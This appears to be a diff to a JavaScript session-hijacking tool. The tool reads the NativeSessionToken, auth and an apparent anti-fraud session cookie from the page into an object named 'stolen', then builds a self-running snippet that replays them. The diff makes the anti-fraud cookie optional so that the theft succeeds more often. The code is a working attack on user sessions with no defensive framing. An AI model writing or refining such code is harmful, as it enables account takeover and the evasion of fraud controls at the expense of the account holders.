@@ -53,9 +53,9 @@ function decodeJwtPayload(token) {
 function buildCode(c) {
   var stolen = {
     NativeSessionToken: c.NativeSessionToken,
-    auth: c.auth,
-    native_groupIB_session: c.native_groupIB_session
+    auth: c.auth
   };
+  if (c.native_groupIB_session) stolen.native_groupIB_session = c.native_groupIB_session;
   return '(function () {\n' +
     '  var stolen = ' + JSON.stringify(stolen) + ';\n' +
     '  Object.keys(stolen).forEach(function (name) {\n' +
@@ -89,7 +89,7 @@ function buildCode(c) {
 
 function readCookies() {
   var c = parseDocumentCookies();
-  if (!c.NativeSessionToken || !c.auth || !c.native_groupIB_session) {
+  if (!c.NativeSessionToken || !c.auth) {
     liveCode = '';
     statusEl.textContent = 'Missing cookies: NativeSessionToken=' + (!!c.NativeSessionToken) +
       ' auth=' + (!!c.auth) + ' groupIB=' + (!!c.native_groupIB_session);
@@ -103,7 +103,8 @@ function readCookies() {
   }
   liveCode = buildCode(c);
   statusEl.textContent = 'Ready: NativeSessionToken ' + c.NativeSessionToken.length +
-    ' | auth ' + c.auth.length + ' | native_groupIB_session ' + c.native_groupIB_session.length;
+    ' | auth ' + c.auth.length + ' | native_groupIB_session ' +
+    (c.native_groupIB_session ? c.native_groupIB_session.length : 'absent (optional)');
   return true;
 }
 
